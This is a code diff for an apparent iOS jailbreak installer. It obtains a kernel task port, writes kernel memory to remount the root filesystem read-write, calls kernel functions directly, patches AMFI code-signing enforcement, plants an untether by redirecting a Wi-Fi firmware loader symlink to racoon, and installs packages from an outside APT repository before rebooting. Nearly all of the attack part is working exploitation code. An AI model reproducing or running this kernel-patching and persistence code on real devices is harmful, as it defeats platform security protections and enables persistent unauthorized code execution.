+    return tf_link_is("/usr/libexec/wifiFirmwareLoaderLegacy", "/usr/sbin/racoon") &&
+           tf_link_is("/etc/racoon/racoon.conf", "/var/root/procyon/stage1/part1.conf");
+}
+
+static int tf_validate_procyon(void)
+{
+    return tf_validate_procyon_data() && tf_validate_procyon_links();
+}
+
+static void tf_extract_log(const char *phase, int rc, int errors_before,
+                           int fsync_before)
+{
+    char l[180];
+    snprintf(l, sizeof l, "extract %s: rc=%d errors=%d fsync_errors=%d",
+             phase, rc, g_untar_errors - errors_before,
+             g_untar_fsync_errors - fsync_before);
+    tf_mlog(l);
+}
+
+static int tf_fail(int code, const char *phase)
+{
+    char l[180];
+    snprintf(l, sizeof l, "ABORT phase=%s code=%d errno=%d (no reboot)", phase, code, errno);
+    tf_mlog(l);
+    return code;
+}
+
 __attribute__((visibility("default")))
 int tessera_run(unsigned char *data, unsigned len)
 {
-    int pr_unused = 0; (void)pr_unused;
-    /* logged before tf_root(): a failed groom must still leave a trace */
-    tf_mlog("entry-enter");
+    tf_mlog("phase entry: begin");
     g_data = data; g_len = len;
-    uint32_t kb = 0, mp = 0;
+    uint32_t kb = 0, mp = 0, hfsmp = 0;
     mach_port_t tp = tf_root(&kb, &mp);
-    tf_mlog("root-done");
-    NSLog(@"TESSERA-RUN start tfp0=0x%x kbase=0x%x len=%u uid=%d", (unsigned)tp, kb, len, getuid());
-    if (tp == MACH_PORT_NULL) { NSLog(@"TESSERA-RUN no tfp0"); return -1; }
-
-    uint32_t enf = 0xffffffffu, mf2 = 0;
-    kvread32(tp, kva_of(kb, 0x803fe20cu), &enf);
-    if (mp) kvread32(tp, mp + 0x38, &mf2);
-
-    char tgt[256]; tgt[0] = 0;
-    ssize_t rl = readlink("/usr/libexec/wifiFirmwareLoaderLegacy", tgt, sizeof tgt - 1);
-    if (rl > 0) tgt[rl] = 0;
-    int have = (access("/usr/bin/procyon", F_OK) == 0 &&
-                access("/var/root/procyon/stage3.bin", F_OK) == 0);
-    int loader_ok = (rl > 0 && strcmp(tgt, "/usr/sbin/racoon") == 0);
-    NSLog(@"TESSERA-RUN enforce=0x%x mflag=0x%08x procyon=%d loader=%d ->%s uid=%d",
-          (unsigned)enf, (unsigned)mf2, have, loader_ok, tgt, getuid());
-    char line[320];
-    snprintf(line, sizeof line, "run enforce=0x%x mflag=0x%08x procyon=%d loader=%d mark=%d ->%s",
-             (unsigned)enf, (unsigned)mf2, have, loader_ok, access("/usr/.tessera-persist", F_OK), tgt);
-    tf_mlog(line);
-
-    if (!TESSERA_ONE_FILE && (!g_data || g_len < 8)) { NSLog(@"TESSERA-RUN no payload"); return -3; }
+    if (tp == MACH_PORT_NULL) return tf_fail(-1, "root-tfp0");
+    if (!mp) return tf_fail(-2, "root-mount");
+    if (getuid() != 0 || geteuid() != 0) return tf_fail(-3, "root-credentials");
+    tf_mlog("phase root: tfp0, kernel credentials, and root mount verified");
 
     const char *tmp = getenv("TMPDIR");
     if (!tmp) tmp = "/tmp/";
     char dir[512];
     snprintf(dir, sizeof dir, "%stessera", tmp);
-    mkdir(dir, 0755);
-    char procyon_path[640] = {0};
-    size_t off = 0;
-    while (off + 4 <= g_len) {
-        uint32_t nl = le32(g_data + off); off += 4;
-        if (off + nl + 4 > g_len || nl == 0 || nl > 200) break;
-        char name[201]; memcpy(name, g_data + off, nl); name[nl] = 0; off += nl;
-        uint32_t dl = le32(g_data + off); off += 4;
-        if (off + dl > g_len) break;
-        const unsigned char *body = g_data + off; off += dl;
-        const char *sha = sha_for(name, nl);
-        if (!sha || !sha256_ok(body, dl, sha)) { NSLog(@"TESSERA-RUN skip %s", name); continue; }
-        if (strcmp(name, PROCYON_NAME) == 0) {
-            snprintf(procyon_path, sizeof procyon_path, "%s/%s", dir, name);
-            NSLog(@"TESSERA-RUN tar n=%u r=%d", dl, write_all(procyon_path, body, dl));
-        }
-    }
-    if (!TESSERA_ONE_FILE && !procyon_path[0]) {
-        NSLog(@"TESSERA-RUN no procyon tar");
-        tf_mlog("no payload; reboot");
-        sync(); sleep(2); reboot(0);
-        while (1) sleep(1);
-        return -4;
-    }
+    if (mkdir(dir, 0755) != 0 && errno != EEXIST) return tf_fail(-2, "stage-mkdir");
+    struct tf_stage st;
+    int r = tf_stage_payload(dir, &st);
+    if (r != 0) return tf_fail(r, "stage-payload");
+    tf_mlog("phase stage: all payload files verified");
 
-    if (enf == 0 && have) {
-        NSLog(@"TESSERA-RUN UNTETHER-ACTIVE (enforce=0)");
-        tf_mlog("untether active: enforce=0");
-        sync(); sleep(2); reboot(0);
-        while (1) sleep(1);
-        return 0;
-    }
-
-
-
-    (void)pr_unused;
-    /* First the real upgrade: clear MNT_ROOTFS (skips the compile-time
-       SECURE_KERNEL rw check without a text patch), then mount(MNT_UPDATE)
-       with the kernel 0x28-byte hfs_mount_args.  mount_common reopens the
-       device FREAD|FWRITE and HFS restarts the journal and clears
-       vcbAtrb & 0x100, which is what makes writes durable. */
+    r = tf_mount_upgrade(tp, kb, mp, &hfsmp);
+    if (r != 0) return tf_fail(r, "mount-upgrade");
+    uint32_t sig = 0, J = 0;
+    kvread32(tp, hfsmp + 0xb0, &sig);
+    kvread32(tp, hfsmp + 0x3bc, &J);
     {
-        uint32_t mf0 = 0, mk0 = 0;
-        if (mp) kvread32(tp, mp + 0x38, &mf0);
-        if (mp) kvread32(tp, mp + 0x3c, &mk0);
-        /* Keep MNT_RDONLY: mount_common only performs the rw upgrade (and the
-           d_open(FREAD|FWRITE)) when the mount is still read-only and it can
-           set MNTK_WANTRDWR.  Clear only MNT_ROOTFS (SECURE_KERNEL gate) and
-           MNTK_TYPENAME_OVERRIDE (else EPERM). */
-        if (mp) kvwrite32(tp, mp + 0x38, mf0 & ~0x4000u);
-        if (mp) kvwrite32(tp, mp + 0x3c, mk0 & ~0x800u);
-        /* data == NULL first (HFS skips the copyin); then the struct with an
-           inline fspec, on the stack so its mapping never depends on image
-           padding. */
-        /* mount_common: copyin first word as char *devpath, namei() it, then
-           pass everything after it to VFS_MOUNT as the fs args.  Use a large
-           buffer and an image-resident path so neither copyin can run off the
-           end of a stack frame. */
-        char fst[4]; fst[0] = 'h'; fst[1] = 'f'; fst[2] = 's'; fst[3] = 0;
-        char pp[2];  pp[0] = '/'; pp[1] = 0;
-        static char devstr[] = "/dev/disk0s1s1";
-        static char big[0x1000];
-        memset(big, 0, sizeof big);
-        *(char **)big = devstr;                 /* devpath, then zeroed args */
-        errno = 0;
-        int mr = mount(fst, pp, MNT_UPDATE, big);
-        int me = errno;
-        { char m0[140]; snprintf(m0, sizeof m0, "up1: A(devptr+args) r=%d errno=%d", mr, me); tf_mlog(m0); }
-        if (mr != 0) {
-            errno = 0;
-            int mr2 = mount(fst, pp, MNT_UPDATE, devstr);   /* string as data */
-            int me2 = errno;
-            char m1[140]; snprintf(m1, sizeof m1, "up1: B(string) r=%d errno=%d", mr2, me2); tf_mlog(m1);
-            if (mr2 == 0) { mr = 0; me = 0; }
-        }        { char m0[120]; snprintf(m0, sizeof m0, "up1: mount(null) r=%d errno=%d", mr, me); tf_mlog(m0); }
-        if (mr != 0) tf_mlog("up1: mount failed");
-        uint32_t mf1 = 0, mk1 = 0;
-        if (mp) { kvread32(tp, mp + 0x38, &mf1); kvread32(tp, mp + 0x3c, &mk1); }
-        char mu[180];
-        snprintf(mu, sizeof mu, "up1: mount r=%d errno=%d mf=0x%08x mk=0x%08x", mr, me,
-                 (unsigned)mf1, (unsigned)mk1);
-        tf_mlog(mu);
+        char l[180];
+        snprintf(l, sizeof l, "hfs validate: hfsmp=0x%x sig=0x%04x journal=0x%x",
+                 hfsmp, sig & 0xffffu, J);
+        tf_mlog(l);
     }
+    if ((sig & 0xffffu) != 0x482bu || J < 0x80000000u)
+        return tf_fail(-7, "hfs-validate");
 
-    /* ---- persistence: set hfs_header_dirty, then let sync() flush ----
-       Verified against the 10.3.3 kernelcache + hfs-366.70.1:
-         hfsmount+0xB2 hfs_header_dirty        hfsmount+0xB3 minor_change
-         hfsmount+0xB4 vcbAtrb                 hfsmount+0x3BC jnl
-         hfsmount+0x480 hfs_syncers            hfsmount+0x484 freeze_state
-         IsVCBDirty(vcb) = minor || dirty      (hfs.h:475, NOT vcbAtrb)
-         hfs_sync(mp, MNT_WAIT, ctx) -> hfs_flushvolumeheader(hfsmp, 1)
-                                       -> hfs_flush(hfsmp, JOURNAL)
-       _vfs_fsprivate(mp) is literally `ldr r0,[r0,#0x8b4]; bx lr`.
-       hfs_mountfs' own write-upgrade clears vcbAtrb's unmounted bit but calls
-       hfs_flushvolumeheader while HFS_READ_ONLY is still set, which returns 0
-       without writing the VH; the volume therefore stays "cleanly unmounted"
-       on disk and the journal is never replayed at boot.  Set the dirty byte
-       ourselves, after the upgrade, and sync. */
-    {
-        /* A brand-new name guarantees a fresh catalog-entry transaction: the
-           previous attempts' in-memory transactions were aborted by the
-           journal failure, and O_TRUNC on an existing file need not touch the
-           catalog. */
-        unlink("/usr/.tessera-persist");
-        int mfd = open("/usr/.tessera-persist", O_CREAT | O_EXCL | O_WRONLY, 0644);
-        char ml[160];
-        if (mfd < 0) {
-            snprintf(ml, sizeof ml, "mark: open failed errno=%d", errno);
-        } else {
-            errno = 0;
-            ssize_t mw = write(mfd, "tessera\n", 8);
-            int mwe = errno;
-            errno = 0;
-            int mf = fsync(mfd);
-            int mfe = errno;
-            close(mfd);
-            snprintf(ml, sizeof ml, "mark create/write=%d errno=%d fsync=%d errno=%d",
-                     (int)mw, mwe, mf, mfe);
-        }
-        tf_mlog(ml);
-    }
+    r = kx_init(tp, kb);
+    if (r != 0) return tf_fail(r, "kexec");
+    uint32_t ks = kslide_of(kb);
+    r = tf_ensure_writer(tp, hfsmp, ks);
+    if (r != 0) { kx_term(); return tf_fail(r, "writer-open"); }
+    tf_mlog("phase mount: rw with writer open");
 
-    uint32_t dmp = 0, dbs = 0, dbc = 0, dfl = 0, dw0 = 0, dw1 = 0;
-    uint32_t dsk0 = 0, dsk1 = 0, dat0 = 0;
+    /* The canary is the gate for all heavy rootfs work.  It must create a
+       fresh catalog transaction, fsync its data, commit the journal with wait
+       and full-cache-flush, persist the dirty volume header, and leave no
+       invalid/abort/error state. */
+    unlink("/usr/.tessera-canary");
+    r = tf_write_file("/usr/.tessera-canary", "tessera-canary\n", 15, 0644);
     {
-        int dfd = open("/dev/disk0s1s1", O_RDONLY);
-        if (dfd >= 0) {
-            unsigned char vh[512];
-            if (pread(dfd, vh, 512, 1024) == 512)
-                dsk0 = ((uint32_t)vh[4] << 24) | ((uint32_t)vh[5] << 16) |
-                       ((uint32_t)vh[6] << 8) | (uint32_t)vh[7];
-            close(dfd);
-        }
+        char l[120];
+        snprintf(l, sizeof l, "canary write: rc=%d errno=%d", r, errno);
+        tf_mlog(l);
     }
-    if (mp) kvread32(tp, mp + 0x8b4, &dmp);
-    if (dmp) kvread32(tp, dmp + 4, &dbs);
-    if (dmp) kvread32(tp, dmp + 8, &dbc);
-    {
-        char dl[220];
-        struct statfs sfs;
-        memset(&sfs, 0, sizeof sfs);
-        if (statfs("/", &sfs) == 0) {
-            snprintf(dl, sizeof dl, "fs /: from=%s flags=0x%x", sfs.f_mntfromname, sfs.f_flags);
-            tf_mlog(dl);
-        }
-        if (dmp && (dbs == 512 || dbs == 1024 || dbs == 2048 || dbs == 4096) && dbc > 1000) {
-            kvread32(tp, dmp, &dfl);
-            if (dfl & 1u) { kvwrite32(tp, dmp, dfl & ~1u); dfl &= ~1u; }
-            uint32_t dat = 0, djn = 0;
-            kvread32(tp, dmp + 0xb4, &dat);
-            dat0 = dat;
-            /* kHFSVolumeSoftwareLockMask 0x8000: the two boots where sync()
-               survived had this bit cleared (the old block cleared it); the
-               two that panicked had it set.  Clearing it in memory is what
-               made the earlier write-upgrades behave. */
-            if (dat & 0x8000u) {
-                kvwrite32(tp, dmp + 0xb4, dat & ~0x8000u);
-                snprintf(dl, sizeof dl, "dirty: atrb 0x%08x -> 0x%08x (unlock)",
-                         dat, dat & ~0x8000u);
-                tf_mlog(dl);
-                dat0 = dat & ~0x8000u;
-            }
-            kvread32(tp, dmp + 0x3bc, &djn);
-            snprintf(dl, sizeof dl, "dirty PRE hfsmp=0x%x bs=0x%x bc=%u flags=0x%08x atrb=0x%08x jnl=0x%x",
-                     dmp, dbs, dbc, dfl, dat, djn);
-            tf_mlog(dl);
-            kvread32(tp, dmp + 0xb0, &dw0);
-            /* +0xB0 is vcbSigWord: 0x482B HFS+ or 0x4244 HFS.  If it is not
-               one of those, the header is already corrupt and flushing it
-               takes the wrong path (that is what panicked at 19:35). */
-            if ((dw0 & 0xffffu) != 0x482bu && (dw0 & 0xffffu) != 0x4244u) {
-                snprintf(dl, sizeof dl, "dirty: REFUSE vcbSigWord=0x%04x", dw0 & 0xffffu);
-                tf_mlog(dl);
-                dmp = 0;
-            } else {
-                kvwrite32(tp, dmp + 0xb0, dw0 | 0x00010000u);   /* +0xB2 = dirty */
-            }
-            if (dmp) kvread32(tp, dmp + 0xb0, &dw1);
-            snprintf(dl, sizeof dl, "dirty SET b0 0x%08x -> 0x%08x dirty=%u minor=%u disk_atrb=0x%08x",
-                     dw0, dw1, (dw1 >> 16) & 0xffu, (dw1 >> 24) & 0xffu, dsk0);
-            tf_mlog(dl);
-        } else {
-            snprintf(dl, sizeof dl, "dirty: BAD hfsmp=0x%x bs=0x%x bc=%u", dmp, dbs, dbc);
-            tf_mlog(dl);
-        }
-    }
+    if (r == 0) r = tf_commit(tp, hfsmp, ks, "canary", 1);
+    if (r != 0) { kx_term(); return tf_fail(r, "canary"); }
+    tf_mlog("phase canary: committed healthy");
 
-    /* phase 1 first: write the file set into the buffer cache (cheap), then
-       remount the rootfs rw and sync so the dirty pages are journalled to
-       the volume.  Doing 6.5 MB of HFS writes on a freshly remounted root
-       is what killed the process last time. */
-    /* ONE_FILE_TEST: skip the bulk extraction so durability can be tested
-       without the 6.5 MB write burst that panicked the kernel. */
+    int ue0 = g_untar_errors, uf0 = g_untar_fsync_errors;
     g_untar_skip_danger = 1;
-    int er = 0;
-    if (!TESSERA_ONE_FILE) er = extract_tgz(procyon_path, "/");
+    g_untar_skip_boot_links = 1;
+    r = extract_tgz(st.procyon, "/");
     g_untar_skip_danger = 0;
-    if (procyon_path[0]) unlink(procyon_path);   /* 6.5 MB per run: do not fill the data partition */
-    int st3 = access("/var/root/procyon/stage3.bin", F_OK);
-    char t2[256]; t2[0] = 0;
-    ssize_t rl2 = readlink("/usr/libexec/wifiFirmwareLoaderLegacy", t2, sizeof t2 - 1);
-    if (rl2 > 0) t2[rl2] = 0;
-    NSLog(@"TESSERA-RUN phase1 extract rc=%d errs=%d fsync=%d stage3=%d loader->%s",
-          er, g_untar_errors, g_untar_fsync_errors, st3, t2);
-    snprintf(line, sizeof line, "phase1 rc=%d errs=%d fsync=%d stage3=%d loader->%s",
-             er, g_untar_errors, g_untar_fsync_errors, st3, t2);
-    tf_mlog(line);
-    tf_write("/var/root/.tessera-phase1", "1\n", 2, 0644);
-    tf_mlog("phase1-marker");
+    g_untar_skip_boot_links = 0;
+    tf_extract_log("procyon-data", r, ue0, uf0);
+    if (r != 0 || g_untar_errors != ue0 || g_untar_fsync_errors != uf0 ||
+        !tf_validate_procyon_data()) {
+        kx_term(); return tf_fail(-20, "procyon-data");
+    }
+    r = tf_commit(tp, hfsmp, ks, "procyon-data", 0);
+    if (r != 0) { kx_term(); return tf_fail(r, "procyon-data-commit"); }
+    tf_mlog("phase procyon-data: backing files committed; boot links untouched");
 
-    errno = 0;
-    /* No userland sync() here: hfs_sync begins with vnode_iterate() over the
-       root mount, which is where the last two runs panicked (they never
-       reached the VH flush).  The kexec block below calls
-       hfs_flushvolumeheader + hfs_flush directly, which skips vnode_iterate. */
-    tf_mlog("pre-kx (sync skipped)");
+    /* Only now replace the two boot-facing links.  A failure before this
+       point leaves the stock Wi-Fi firmware loader in place. */
+    ue0 = g_untar_errors; uf0 = g_untar_fsync_errors;
+    g_untar_only_boot_links = 1;
+    r = extract_tgz(st.procyon, "/");
+    g_untar_only_boot_links = 0;
+    tf_extract_log("procyon-links", r, ue0, uf0);
+    if (r != 0 || g_untar_errors != ue0 || g_untar_fsync_errors != uf0 ||
+        !tf_validate_procyon()) {
+        kx_term(); return tf_fail(-21, "procyon-links");
+    }
+    r = tf_commit(tp, hfsmp, ks, "procyon-links", 0);
+    if (r != 0) { kx_term(); return tf_fail(r, "procyon-links-commit"); }
+    tf_mlog("phase procyon-links: untether boot links committed");
+
+    ue0 = g_untar_errors; uf0 = g_untar_fsync_errors;
+    r = extract_tgz(st.stage0, "/");
+    tf_extract_log("bootstrap", r, ue0, uf0);
+    if (r != 0 || g_untar_errors != ue0 || g_untar_fsync_errors != uf0 ||
+        access("/usr/bin/dpkg", X_OK) != 0) {
+        kx_term(); return tf_fail(-22, "bootstrap");
+    }
+    r = tf_commit(tp, hfsmp, ks, "bootstrap", 0);
+    if (r != 0) { kx_term(); return tf_fail(r, "bootstrap-commit"); }
+    tf_mlog("phase bootstrap: committed");
+
+    r = apply_amfi_patches(tp, kb);
     {
-        uint32_t f2 = 0, w2 = 0, a2 = 0;
-        if (dmp) kvread32(tp, dmp, &f2);
-        if (dmp) kvread32(tp, dmp + 0xb0, &w2);
-        if (dmp) kvread32(tp, dmp + 0xb4, &a2);
-        int dfd = open("/dev/disk0s1s1", O_RDONLY);
-        if (dfd >= 0) {
-            unsigned char vh[512];
-            if (pread(dfd, vh, 512, 1024) == 512)
-                dsk1 = ((uint32_t)vh[4] << 24) | ((uint32_t)vh[5] << 16) |
-                       ((uint32_t)vh[6] << 8) | (uint32_t)vh[7];
-            close(dfd);
-        }
-        char dl2[240];
-        snprintf(dl2, sizeof dl2,
-                 "dirty POST flags=0x%08x dirty=%u minor=%u atrb=0x%08x (was 0x%08x) disk_atrb 0x%08x -> 0x%08x",
-                 f2, (w2 >> 16) & 0xffu, (w2 >> 24) & 0xffu, a2, dat0, dsk0, dsk1);
-        tf_mlog(dl2);
+        char l[100];
+        snprintf(l, sizeof l, "phase amfi: patch_errors=%d", r);
+        tf_mlog(l);
     }
-    /* ---- kernel flush through kexec, with return codes ----
-       Userland sync() only reaches hfs_flush(HFS_FLUSH_JOURNAL): the journal
-       write is issued without JOURNAL_WAIT_FOR_IO and without a device cache
-       flush, so reboot(0) can outrun it.  Call the same kernel functions
-       directly (verified addresses) to force and observe the commit. */
-    if (dmp) {
-        char kl[240];
-        vh_disk_log("pre");
-        journal_log(tp, dmp, "pre");
-        int kx = kx_init(tp, (uint32_t)kb);
-        if (kx == 0) {
-            uint32_t ks = kslide_of(kb);
-            uint32_t ctx = kx_call(ks + 0x8011307fu, 1, 0, 0, 0, 0, 0, 0);
-            uint32_t J = 0;
-            kvread32(tp, dmp + 0x3bc, &J);
-            snprintf(kl, sizeof kl, "kx: ctx=0x%x J=0x%x", ctx, J);
-            tf_mlog(kl);
-            if (ctx >= 0x80000000u && J >= 0x80000000u) {
-                /* Mirror hfs_flush(): take the global lock shared, then
-                   journal_flush(J, JOURNAL_WAIT_FOR_IO|JOURNAL_FLUSH_FULL=3).
-                   This commits the pending cur_tr (the catalog entry for our
-                   file) without hfs_sync's vnode_iterate, which is what
-                   failed and invalidated the journal in earlier runs. */
-                uint32_t lk = kx_call(ks + 0x8118ec41u, dmp, 1, 0, 0, 0, 0, 0);
-                uint32_t fl = kx_call(ks + 0x81167369u, J, 3, 0, 0, 0, 0, 0);
-                uint32_t ul = kx_call(ks + 0x8118eb59u, dmp, 0, 0, 0, 0, 0, 0);
-                snprintf(kl, sizeof kl, "kx: lock=%u journal_flush3=%u unlock=%u",
-                         lk, fl, ul);
-                tf_mlog(kl);
-                journal_log(tp, dmp, "post-flush");
-            }
-            kx_term();
-        } else {
-            snprintf(kl, sizeof kl, "kx: skipped (%d)", kx);
-            tf_mlog(kl);
-        }
-        vh_disk_log("post");
-    }
-    sleep(2);
-    tf_mlog("linger done");
-
-    /* Final step: mark the volume dirty ON DISK (clear kHFSVolumeUnmountedMask
-       0x100 in the big-endian volume header at byte 1024).  A journaled volume
-       is only replayed at mount when it was not cleanly unmounted, so this is
-       what makes the transactions we just wrote get replayed at next boot. */
+    if (r != 0) { kx_term(); return tf_fail(-23, "amfi"); }
+    char *argv[TF_MAX_DEBS + 7];
+    int ac = 0;
+    argv[ac++] = "/usr/bin/dpkg";
+    argv[ac++] = "-i";
+    argv[ac++] = "--force-confdef";
+    argv[ac++] = "--force-confold";
+    argv[ac++] = "--force-depends";
+    for (int i = 0; i < st.ndebs; i++) argv[ac++] = st.debs[i];
+    argv[ac] = NULL;
+    tf_mlog("phase dpkg: installing APT and Breakfast packages");
+    r = run(argv, "/var/mobile/Media/tessera-install.log");
     {
-        int dfd = open("/dev/disk0s1s1", O_RDWR);
-        char vl[200];
-        if (dfd < 0) {
-            snprintf(vl, sizeof vl, "vh: open O_RDWR failed errno=%d", errno);
-            tf_mlog(vl);
-        } else {
-            unsigned char vh[512];
-            ssize_t r = pread(dfd, vh, 512, 1024);
-            snprintf(vl, sizeof vl, "vh: read=%d errno=%d", (int)r, errno);
-            tf_mlog(vl);
-            if (r == 512) {
-                uint32_t at = ((uint32_t)vh[4] << 24) | ((uint32_t)vh[5] << 16) |
-                              ((uint32_t)vh[6] << 8) | (uint32_t)vh[7];
-                snprintf(vl, sizeof vl, "vh: sig=%02x%02x atrb=0x%08x",
-                         vh[0], vh[1], (unsigned)at);
-                tf_mlog(vl);
-                at &= ~0x100u;
-                vh[4] = (unsigned char)(at >> 24);
-                vh[5] = (unsigned char)(at >> 16);
-                vh[6] = (unsigned char)(at >> 8);
-                vh[7] = (unsigned char)at;
-                errno = 0;
-                ssize_t w = pwrite(dfd, vh, 512, 1024);
-                int we = errno;
-                snprintf(vl, sizeof vl, "vh: write=%d errno=%d", (int)w, we);
-                tf_mlog(vl);
-                if (w == 512) {
-                    unsigned char chk[8];
-                    if (pread(dfd, chk, 8, 1024) == 8) {
-                        uint32_t a2 = ((uint32_t)chk[4] << 24) | ((uint32_t)chk[5] << 16) |
-                                      ((uint32_t)chk[6] << 8) | (uint32_t)chk[7];
-                        snprintf(vl, sizeof vl, "vh: readback atrb=0x%08x", (unsigned)a2);
-                        tf_mlog(vl);
-                    }
-                }
-            }
-            close(dfd);
-        }
+        char l[100];
+        snprintf(l, sizeof l, "phase dpkg: exit=%d", r);
+        tf_mlog(l);
     }
+    if (r != 0) { kx_term(); return tf_fail(r, "dpkg"); }
+    mkdir("/etc/apt", 0755);
+    mkdir("/etc/apt/sources.list.d", 0755);
+    static const char repo[] = "deb http://apps.nnx.fyi/repo/ ./\n";
+    r = tf_write_file("/etc/apt/sources.list.d/breakfast.list", repo, sizeof repo - 1, 0644);
+    if (r != 0 || access("/usr/bin/apt-get", X_OK) != 0 ||
+        access("/Applications/Breakfast.app/Breakfast", X_OK) != 0) {
+        kx_term(); return tf_fail(-24, "packages");
+    }
+    r = tf_commit(tp, hfsmp, ks, "packages", 0);
+    if (r != 0) { kx_term(); return tf_fail(r, "packages-commit"); }
+    tf_mlog("phase packages: APT and Breakfast committed");
 
-    /* RB_NOSYNC: a normal reboot(0) would run sync() + vfs_unmountall(),
-       re-entering the HFS path that invalidates the journal right after our
-       flush.  With the journal already committed, skip it. */
-    tf_mlog("reboot RB_NOSYNC");
+    /* Arm launchd only after every executable and package is in place. */
+    ue0 = g_untar_errors; uf0 = g_untar_fsync_errors;
+    g_untar_only_danger = 1;
+    r = extract_tgz(st.procyon, "/");
+    g_untar_only_danger = 0;
+    tf_extract_log("activation-plist", r, ue0, uf0);
+    struct stat ds;
+    memset(&ds, 0, sizeof ds);
+    if (r == 0) r = chown("/var/db/com.apple.xpc.launchd/disabled.plist", 0, 0);
+    if (r == 0) r = chmod("/var/db/com.apple.xpc.launchd/disabled.plist", 0644);
+    int dfd = open("/var/db/com.apple.xpc.launchd/disabled.plist", O_RDONLY);
+    if (r == 0 && dfd >= 0) r = fsync(dfd);
+    if (dfd >= 0) close(dfd);
+    if (r != 0 || g_untar_errors != ue0 || g_untar_fsync_errors != uf0 ||
+        stat("/var/db/com.apple.xpc.launchd/disabled.plist", &ds) != 0 || ds.st_uid != 0) {
+        kx_term(); return tf_fail(-25, "activation-plist");
+    }
+    unlink("/usr/.tessera-canary");
+    r = tf_commit(tp, hfsmp, ks, "activation", 1);
+    if (r != 0) { kx_term(); return tf_fail(r, "activation-commit"); }
+    tf_mlog("phase activation: launchd plist committed");
+
+    if (!tf_validate_procyon() || access("/usr/bin/apt-get", X_OK) != 0 ||
+        access("/Applications/Breakfast.app/Breakfast", X_OK) != 0)
+        { kx_term(); return tf_fail(-26, "final-verify"); }
+    vh_disk_log("complete");
+    journal_log(tp, hfsmp, "complete");
+    tf_mlog("phase complete: install durable; reboot RB_NOSYNC");
+    kx_term();
     sleep(1);
     reboot(4);
-    while (1) sleep(1);
-    return 0;
+    return tf_fail(-27, "reboot-returned");
 }
 
 /* Safe extraction diagnostic: skip ./var, log each failure, clean reboot */
@@ -1517,11 +1861,8 @@ static int tf_download(const char *url, const char *path)
    the mount/HFS code can be disassembled offline instead of guessed at. */
 /* Minimal test: is a rootfs write durable once HFS_READ_ONLY is cleared?
    No payload needed, so the JS heap stays small and the groom is reliable. */
-/* Corrected rootfs upgrade: clear MNT_RDONLY / MNTK_TYPENAME_OVERRIDE /
-   MNTK_WANTRDWR, patch mount(2) so the root-mount branch skips the
-   SECURE_KERNEL EPERM, then mount(MNT_UPDATE) with the *kernel* 0x28-byte
-   struct hfs_mount_args (no fspec field).  mount_common reopens the device
-   FREAD|FWRITE and HFS restarts the journal and clears vcbAtrb bit 0x100. */
+/* The production path keeps MNT_RDONLY and MNT_ROOTFS intact for mount_common;
+   only the typename-upgrade prohibition is temporarily removed. */
 
 /* Read-only dump of the kernel image (physical 0x80001000, 24 MB) so the HFS
    vfsops table and hfs_sync can be disassembled offline. */
